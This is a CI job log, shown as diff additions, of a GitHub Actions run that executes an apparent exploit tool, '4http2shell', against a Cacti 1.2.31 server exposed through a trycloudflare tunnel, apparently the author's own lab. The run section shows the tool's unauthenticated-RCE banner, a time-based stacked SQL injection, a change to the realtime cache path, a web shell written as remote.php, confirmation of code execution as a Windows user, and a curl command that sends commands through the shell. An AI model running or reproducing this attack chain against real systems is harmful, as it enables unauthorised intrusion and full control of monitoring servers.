@@ -1,0 +1,255 @@
+probe	Set up job	´╗┐2026-11-27T14:15:21.7932316Z Current runner version: '2.338.2'
+probe	Set up job	2026-11-27T14:15:21.7949546Z ##[group]Runner Image Provisioner
+probe	Set up job	2026-11-27T14:15:21.7950342Z Hosted Compute Agent
+probe	Set up job	2026-11-27T14:15:21.7950754Z Version: 20261111.635
+probe	Set up job	2026-11-27T14:15:21.7951267Z Commit: b8a594ea514ff44cadb5342986c68b1eac6e22ed
+probe	Set up job	2026-11-27T14:15:21.7951876Z Build Date: 2026-11-11T01:49:01Z
+probe	Set up job	2026-11-27T14:15:21.7952407Z Worker ID: {116c3f05-2174-49dd-ae7b-2732af64e82d}
+probe	Set up job	2026-11-27T14:15:21.7952943Z Region: us-west-2
+probe	Set up job	2026-11-27T14:15:21.7953336Z Cloud: AWS
+probe	Set up job	2026-11-27T14:15:21.7953712Z ##[endgroup]
+probe	Set up job	2026-11-27T14:15:21.7954670Z ##[group]Operating System
+probe	Set up job	2026-11-27T14:15:21.7955149Z Ubuntu
+probe	Set up job	2026-11-27T14:15:21.7955551Z 26.04.1
+probe	Set up job	2026-11-27T14:15:21.7955910Z LTS
+probe	Set up job	2026-11-27T14:15:21.7956277Z ##[endgroup]
+probe	Set up job	2026-11-27T14:15:21.7956673Z ##[group]Runner Image
+probe	Set up job	2026-11-27T14:15:21.7957107Z Image: ubuntu-26.04
+probe	Set up job	2026-11-27T14:15:21.7957515Z Version: 20261122.9.1
+probe	Set up job	2026-11-27T14:15:21.7958251Z Included Software: https://github.com/actions/runner-images/blob/ubuntu26/20261122.9/images/ubuntu/Ubuntu2604-Readme.md
+probe	Set up job	2026-11-27T14:15:21.7959711Z Image Release: https://github.com/actions/runner-images/releases/tag/ubuntu26%2F20261122.9
+probe	Set up job	2026-11-27T14:15:21.7960411Z ##[endgroup]
+probe	Set up job	2026-11-27T14:15:21.7961286Z ##[group]GITHUB_TOKEN Permissions
+probe	Set up job	2026-11-27T14:15:21.7962887Z Contents: read
+probe	Set up job	2026-11-27T14:15:21.7963317Z Metadata: read
+probe	Set up job	2026-11-27T14:15:21.7963728Z Packages: read
+probe	Set up job	2026-11-27T14:15:21.7964374Z ##[endgroup]
+probe	Set up job	2026-11-27T14:15:21.7965891Z Secret source: Actions
+probe	Set up job	2026-11-27T14:15:21.7966502Z Cache mode: write
+probe	Set up job	2026-11-27T14:15:21.7967025Z Prepare workflow directory
+probe	Set up job	2026-11-27T14:15:21.8194525Z Prepare all required actions
+probe	Set up job	2026-11-27T14:15:21.8244765Z Getting action download info
+probe	Set up job	2026-11-27T14:15:22.1738798Z Download action repository 'actions/checkout@v4' (SHA:11d5960a326750d5838078e36cf38b85af677262)
+probe	Set up job	2026-11-27T14:15:23.5856491Z Download action repository 'actions/setup-python@v5' (SHA:a26af69be951a213d495a4c3e4e4022e16d87065)
+probe	Set up job	2026-11-27T14:15:23.8779232Z Complete job name: probe
+probe	Run actions/checkout@v4	´╗┐2026-11-27T14:15:23.9506365Z ##[group]Run actions/checkout@v4
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9507624Z with:
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9508443Z   repository: thiscitze/cacti-4http2shell
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9515786Z   token: ***
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9516636Z   ssh-strict: true
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9517460Z   ssh-user: git
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9518268Z   persist-credentials: true
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9519277Z   clean: true
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9520076Z   sparse-checkout-cone-mode: true
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9521028Z   fetch-depth: 1
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9521807Z   fetch-tags: false
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9522605Z   show-progress: true
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9523410Z   lfs: false
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9524164Z   submodules: false
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9524990Z   set-safe-directory: true
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9525903Z   allow-unsafe-pr-checkout: false
+probe	Run actions/checkout@v4	2026-11-27T14:15:23.9527038Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8614077Z Syncing repository: thiscitze/cacti-4http2shell
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8616059Z ##[group]Getting Git version info
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8616634Z Working directory is '/home/runner/work/cacti-4http2shell/cacti-4http2shell'
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8617727Z [command]/usr/bin/git version
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8618032Z git version 2.56.1
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8619525Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8627002Z Temporarily overriding HOME='/home/runner/work/_temp/dea82f65-cb62-41a3-827f-73daf40cc99a' before making global git config changes
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8628275Z Adding repository directory to the temporary git global config as a safe directory
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.8630902Z [command]/usr/bin/git config --global --add safe.directory /home/runner/work/cacti-4http2shell/cacti-4http2shell
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9143025Z Deleting the contents of '/home/runner/work/cacti-4http2shell/cacti-4http2shell'
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9152429Z ##[group]Initializing the repository
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9154916Z [command]/usr/bin/git init /home/runner/work/cacti-4http2shell/cacti-4http2shell
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9270895Z hint: Using 'master' as the name for the initial branch. This default branch name
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9272063Z hint: will change to "main" in Git 3.0. To configure the initial branch name
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9272548Z hint: to use in all of your new repositories, which will suppress this warning,
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9272997Z hint: call:
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9273274Z hint:
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9273629Z hint: 	git config --global init.defaultBranch <name>
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9274030Z hint:
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9274377Z hint: Names commonly chosen instead of 'master' are 'main', 'trunk' and
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9274842Z hint: 'development'. The just-created branch can be renamed via this command:
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9275226Z hint:
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9275483Z hint: 	git branch -m <name>
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9275773Z hint:
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9276118Z hint: Disable this message with "git config set advice.defaultBranchName false"
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9310322Z Initialized empty Git repository in /home/runner/work/cacti-4http2shell/cacti-4http2shell/.git/
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9374568Z [command]/usr/bin/git remote add origin https://github.com/thiscitze/cacti-4http2shell
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9376380Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9377065Z ##[group]Disabling automatic garbage collection
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9377705Z [command]/usr/bin/git config --local gc.auto 0
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9399685Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9400442Z ##[group]Setting up auth
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9404427Z [command]/usr/bin/git config --local --name-only --get-regexp core\.sshCommand
+probe	Run actions/checkout@v4	2026-11-27T14:15:27.9427990Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :"
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3485173Z [command]/usr/bin/git config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3509832Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :"
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3688658Z [command]/usr/bin/git config --local --name-only --get-regexp ^includeIf\.gitdir:
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3710217Z [command]/usr/bin/git submodule foreach --recursive git config --local --show-origin --name-only --get-regexp remote.origin.url
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3882909Z [command]/usr/bin/git config --local http.https://github.com/.extraheader AUTHORIZATION: basic ***
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3906792Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3907874Z ##[group]Fetching the repository
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.3913471Z [command]/usr/bin/git -c protocol.version=2 fetch --no-tags --prune --no-recurse-submodules --depth=1 origin +6ad509b3e63fb760ac392a900fbeed773f657901:refs/remotes/origin/master
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8763965Z From https://github.com/thiscitze/cacti-4http2shell
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8764642Z  * [new ref]         6ad509b3e63fb760ac392a900fbeed773f657901 -> origin/master
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8767935Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8768423Z ##[group]Determining the checkout info
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8770004Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8774756Z [command]/usr/bin/git sparse-checkout disable
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8820850Z [command]/usr/bin/git config --local --unset-all extensions.worktreeConfig
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8841440Z ##[group]Checking out the ref
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8844753Z [command]/usr/bin/git checkout --progress --force -B master refs/remotes/origin/master
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8903696Z Reset branch 'master'
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8914415Z branch 'master' set up to track 'origin/master'.
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8917218Z ##[endgroup]
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8959395Z [command]/usr/bin/git log -1 --format=%H
+probe	Run actions/checkout@v4	2026-11-27T14:15:28.8975434Z 6ad509b3e63fb760ac392a900fbeed773f657901
+probe	Run actions/setup-python@v5	´╗┐2026-11-27T14:15:28.9195294Z ##[group]Run actions/setup-python@v5
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9195605Z with:
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9195839Z   python-version: 3.12
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9196065Z   check-latest: false
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9197817Z   token: ***
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9198059Z   update-environment: true
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9198422Z   allow-prereleases: false
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9198997Z   freethreaded: false
+probe	Run actions/setup-python@v5	2026-11-27T14:15:28.9199313Z ##[endgroup]
+probe	Run actions/setup-python@v5	2026-11-27T14:15:29.0187195Z ##[group]Installed versions
+probe	Run actions/setup-python@v5	2026-11-27T14:15:29.4735545Z (node:2346) [DEP0040] DeprecationWarning: The `punycode` module is deprecated. Please use a userland alternative instead.
+probe	Run actions/setup-python@v5	2026-11-27T14:15:29.4736459Z (Use `node --trace-deprecation ...` to show where the warning was created)
+probe	Run actions/setup-python@v5	2026-11-27T14:15:29.4736925Z Successfully set up CPython (3.12.16)
+probe	Run actions/setup-python@v5	2026-11-27T14:15:29.4737630Z ##[endgroup]
+probe	Run pip install -r requirements.txt	´╗┐2026-11-27T14:15:29.4898431Z ##[group]Run pip install -r requirements.txt
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.4899271Z ^[[36;1mpip install -r requirements.txt^[[0m
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9761192Z shell: /usr/bin/bash -e {0}
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9761743Z env:
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9762070Z   pythonLocation: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9762469Z   PKG_CONFIG_PATH: /opt/hostedtoolcache/Python/3.12.16/x64/lib/pkgconfig
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9762886Z   Python_ROOT_DIR: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9763294Z   Python2_ROOT_DIR: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9763664Z   Python3_ROOT_DIR: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9764019Z   LD_LIBRARY_PATH: /opt/hostedtoolcache/Python/3.12.16/x64/lib
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:29.9764312Z ##[endgroup]
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.8432310Z Collecting rich>=13 (from -r requirements.txt (line 1))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.8753124Z   Downloading rich-15.0.0-py3-none-any.whl.metadata (18 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.8960533Z Collecting requests>=2.31 (from -r requirements.txt (line 2))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.9037810Z   Downloading requests-2.34.2-py3-none-any.whl.metadata (4.8 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.9192374Z Collecting markdown-it-py>=2.2.0 (from rich>=13->-r requirements.txt (line 1))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.9276540Z   Downloading markdown_it_py-4.3.0-py3-none-any.whl.metadata (7.9 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.9445902Z Collecting pygments<3.0.0,>=2.13.0 (from rich>=13->-r requirements.txt (line 1))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:34.9519902Z   Downloading pygments-2.21.0-py3-none-any.whl.metadata (2.5 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.0540180Z Collecting charset_normalizer<4,>=2 (from requests>=2.31->-r requirements.txt (line 2))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.0615271Z   Downloading charset_normalizer-3.5.3-cp312-cp312-manylinux1_x86_64.manylinux_2_28_x86_64.manylinux_2_5_x86_64.whl.metadata (43 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.0829527Z Collecting idna<4,>=2.5 (from requests>=2.31->-r requirements.txt (line 2))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.0905849Z   Downloading idna-3.20-py3-none-any.whl.metadata (7.2 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1085163Z Collecting urllib3<3,>=1.26 (from requests>=2.31->-r requirements.txt (line 2))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1161003Z   Downloading urllib3-2.8.0-py3-none-any.whl.metadata (7.4 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1345335Z Collecting certifi>=2023.5.7 (from requests>=2.31->-r requirements.txt (line 2))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1424345Z   Downloading certifi-2026.11.20-py3-none-any.whl.metadata (2.5 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1545919Z Collecting mdurl~=0.1 (from markdown-it-py>=2.2.0->rich>=13->-r requirements.txt (line 1))
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1619394Z   Downloading mdurl-0.1.2-py3-none-any.whl.metadata (1.6 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1713804Z Downloading rich-15.0.0-py3-none-any.whl (310 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.1918443Z Downloading pygments-2.21.0-py3-none-any.whl (1.3 MB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.2491867Z    ÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöü 1.3/1.3 MB 79.9 MB/s  0:00:00
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.2568061Z Downloading requests-2.34.2-py3-none-any.whl (73 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.2661064Z Downloading charset_normalizer-3.5.3-cp312-cp312-manylinux1_x86_64.manylinux_2_28_x86_64.manylinux_2_5_x86_64.whl (257 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.2751958Z Downloading idna-3.20-py3-none-any.whl (69 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.2839044Z Downloading urllib3-2.8.0-py3-none-any.whl (135 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.2928232Z Downloading certifi-2026.11.20-py3-none-any.whl (127 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.3026686Z Downloading markdown_it_py-4.3.0-py3-none-any.whl (96 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.3114051Z Downloading mdurl-0.1.2-py3-none-any.whl (10.0 kB)
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:35.7527068Z Installing collected packages: urllib3, pygments, mdurl, idna, charset_normalizer, certifi, requests, markdown-it-py, rich
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:36.5198666Z 
+probe	Run pip install -r requirements.txt	2026-11-27T14:15:36.5212782Z Successfully installed certifi-2026.11.20 charset_normalizer-3.5.3 idna-3.20 markdown-it-py-4.3.0 mdurl-0.1.2 pygments-2.21.0 requests-2.34.2 rich-15.0.0 urllib3-2.8.0
+probe	run	´╗┐2026-11-27T14:15:36.5810752Z ##[group]Run set +e
+probe	run	2026-11-27T14:15:36.5811056Z ^[[36;1mset +e^[[0m
+probe	run	2026-11-27T14:15:36.5811332Z ^[[36;1mIFS=',' read -ra LIST <<< "$TARGETS"^[[0m
+probe	run	2026-11-27T14:15:36.5811655Z ^[[36;1mfor t in "${LIST[@]}"; do^[[0m
+probe	run	2026-11-27T14:15:36.5811909Z ^[[36;1m  t="$(echo "$t" | xargs)"^[[0m
+probe	run	2026-11-27T14:15:36.5812167Z ^[[36;1m  [ -z "$t" ] && continue^[[0m
+probe	run	2026-11-27T14:15:36.5812416Z ^[[36;1m  echo "=================== $t"^[[0m
+probe	run	2026-11-27T14:15:36.5812789Z ^[[36;1m  timeout 120 python -X utf8 4http2shell.py -u "$t" $EXTRA 2>&1 | tail -n 60^[[0m
+probe	run	2026-11-27T14:15:36.5813185Z ^[[36;1m  echo "---- exit ${PIPESTATUS[0]}"^[[0m
+probe	run	2026-11-27T14:15:36.5813474Z ^[[36;1mdone^[[0m
+probe	run	2026-11-27T14:15:36.5844574Z shell: /usr/bin/bash -e {0}
+probe	run	2026-11-27T14:15:36.5845006Z env:
+probe	run	2026-11-27T14:15:36.5845282Z   pythonLocation: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	run	2026-11-27T14:15:36.5845653Z   PKG_CONFIG_PATH: /opt/hostedtoolcache/Python/3.12.16/x64/lib/pkgconfig
+probe	run	2026-11-27T14:15:36.5846031Z   Python_ROOT_DIR: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	run	2026-11-27T14:15:36.5846492Z   Python2_ROOT_DIR: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	run	2026-11-27T14:15:36.5846838Z   Python3_ROOT_DIR: /opt/hostedtoolcache/Python/3.12.16/x64
+probe	run	2026-11-27T14:15:36.5847180Z   LD_LIBRARY_PATH: /opt/hostedtoolcache/Python/3.12.16/x64/lib
+probe	run	2026-11-27T14:15:36.5847603Z   TARGETS: https://red-discussions-skirt-enclosed.trycloudflare.com
+probe	run	2026-11-27T14:15:36.5848129Z   EXTRA: --os win -W C:/Users/thero/AppData/Local/Temp/cactilab/cacti-release-1.2.31 -s 4 -g 1 -l 1 -n remote
+probe	run	2026-11-27T14:15:36.5848676Z ##[endgroup]
+probe	run	2026-11-27T14:15:36.5935926Z =================== https://red-discussions-skirt-enclosed.trycloudflare.com
+probe	run	2026-11-27T14:15:55.0584375Z        Ôûê   Ôûê Ôûê   Ôûê ÔûÇÔûÇÔûÇÔûÇÔûÇ ÔûÇÔûÇÔûÇÔûÇÔûÇ ÔûêÔûÇÔûÇÔûÇÔûê ÔûêÔûÇÔûÇÔûÇÔûê ÔûêÔûÇÔûÇÔûÇÔûê Ôûê   Ôûê ÔûêÔûÇÔûÇÔûÇÔûÇ Ôûê     Ôûê            
+probe	run	2026-11-27T14:15:55.0584939Z        Ôûê   Ôûê Ôûê   Ôûê   Ôûê     Ôûê   Ôûê   Ôûê     Ôûê Ôûê     Ôûê   Ôûê Ôûê     Ôûê     Ôûê            
+probe	run	2026-11-27T14:15:55.0585398Z        Ôûê Ôûê Ôûê ÔûêÔûÇÔûÇÔûÇÔûê   Ôûê     Ôûê   ÔûêÔûÇÔûÇÔûÇ  ÔûÇÔûÇÔûÇÔûÇÔûÇ ÔûêÔûÇÔûÇÔûÇÔûê ÔûêÔûÇÔûÇÔûÇÔûê ÔûêÔûÇÔûÇÔûÇ  Ôûê     Ôûê            
+probe	run	2026-11-27T14:15:55.0585817Z        ÔûêÔûÇÔûê Ôûê Ôûê   Ôûê   Ôûê     Ôûê   Ôûê     Ôûê         Ôûê Ôûê   Ôûê Ôûê     Ôûê     Ôûê            
+probe	run	2026-11-27T14:15:55.0586264Z            Ôûê Ôûê   Ôûê   Ôûê     Ôûê   Ôûê     Ôûê         Ôûê Ôûê   Ôûê Ôûê     Ôûê     Ôûê            
+probe	run	2026-11-27T14:15:55.0586776Z            Ôûê Ôûê   Ôûê   Ôûê     Ôûê   Ôûê     ÔûêÔûäÔûäÔûäÔûä ÔûêÔûäÔûäÔûäÔûê Ôûê   Ôûê ÔûêÔûäÔûäÔûäÔûä ÔûêÔûäÔûäÔûäÔûê ÔûêÔûäÔûäÔûäÔûê        
+probe	run	2026-11-27T14:15:55.0587198Z                                                                                 
+probe	run	2026-11-27T14:15:55.0587778Z               unauthenticated rce  ┬À  cacti 1.x  ┬À  guest account               
+probe	run	2026-11-27T14:15:55.0588290Z                                   by thiscitze                                  
+probe	run	2026-11-27T14:15:55.0588700Z 
+probe	run	2026-11-27T14:15:55.0589014Z Ôò¡ÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔò«
+probe	run	2026-11-27T14:15:55.0589732Z Ôöé   target   https://red-discussions-skirt-enclosed.trycloudflare.com          Ôöé
+probe	run	2026-11-27T14:15:55.0590445Z Ôöé       os   win                                                               Ôöé
+probe	run	2026-11-27T14:15:55.0591002Z Ôöé  webroot   C:/Users/thero/AppData/Local/Temp/cactilab/cacti-release-1.2.31   Ôöé
+probe	run	2026-11-27T14:15:55.0591463Z Ôöé    shell   remote.php                                                        Ôöé
+probe	run	2026-11-27T14:15:55.0591991Z Ôò░ÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔò»
+probe	run	2026-11-27T14:15:55.0592271Z 
+probe	run	2026-11-27T14:15:55.0592429Z Ô£ô preflight: guest session, csrf, preview
+probe	run	2026-11-27T14:15:55.0592707Z   baseline     441 ms  
+probe	run	2026-11-27T14:15:55.0592954Z   injected    4420 ms  
+probe	run	2026-11-27T14:15:55.0593252Z Ô£ô sql injection: stacked statement, 4s window
+probe	run	2026-11-27T14:15:55.0594037Z   realtime_cache_path -> C:/Windows/Temp
+probe	run	2026-11-27T14:15:55.0594530Z   data_local.host_id aligned with poller_item
+probe	run	2026-11-27T14:15:55.0594958Z Ô£ô environment: realtime cache, host alignment
+probe	run	2026-11-27T14:15:55.0595351Z                                                                             
+probe	run	2026-11-27T14:15:55.0595735Z   webroot                           preview    realtime     fetch   result  
+probe	run	2026-11-27T14:15:55.0596315Z  ÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöüÔöü 
+probe	run	2026-11-27T14:15:55.0596953Z   ÔÇĞcti-release-1.2.31/remote.php      824ms      2115ms       38B   hit     
+probe	run	2026-11-27T14:15:55.0597330Z                                                                             
+probe	run	2026-11-27T14:15:55.0597637Z Ô£ô upload: write shell, verify over http
+probe	run	2026-11-27T14:15:55.0597795Z 
+probe	run	2026-11-27T14:15:55.0598027Z Ôò¡ÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔò«
+probe	run	2026-11-27T14:15:55.0598390Z Ôöé                                                                              Ôöé
+probe	run	2026-11-27T14:15:55.0598940Z Ôöé  SHELL DROPPED                                                               Ôöé
+probe	run	2026-11-27T14:15:55.0599318Z Ôöé                                                                              Ôöé
+probe	run	2026-11-27T14:15:55.0599765Z Ôöé    target    https://red-discussions-skirt-enclosed.trycloudflare.com        Ôöé
+probe	run	2026-11-27T14:15:55.0600364Z Ôöé     shell    https://red-discussions-skirt-enclosed.trycloudflare.com/rem    Ôöé
+probe	run	2026-11-27T14:15:55.0600857Z Ôöé              ote.php                                                         Ôöé
+probe	run	2026-11-27T14:15:55.0601336Z Ôöé    verify    desktop-ziu4hva\thero                                           Ôöé
+probe	run	2026-11-27T14:15:55.0601734Z Ôöé      time    18.0s                                                           Ôöé
+probe	run	2026-11-27T14:15:55.0602068Z Ôöé                                                                              Ôöé
+probe	run	2026-11-27T14:15:55.0602411Z Ôöé  curl                                                                        Ôöé
+probe	run	2026-11-27T14:15:55.0602897Z Ôöé  'https://red-discussions-skirt-enclosed.trycloudflare.com/remote.php?c=id'  Ôöé
+probe	run	2026-11-27T14:15:55.0603583Z Ôöé                                                                              Ôöé
+probe	run	2026-11-27T14:15:55.0603983Z Ôöé  revert: UPDATE poller_item SET action=<original>, arg1=<original> WHERE     Ôöé
+probe	run	2026-11-27T14:15:55.0604397Z Ôöé  local_data_id=<id>;                                                         Ôöé
+probe	run	2026-11-27T14:15:55.0604772Z Ôöé                                                                              Ôöé
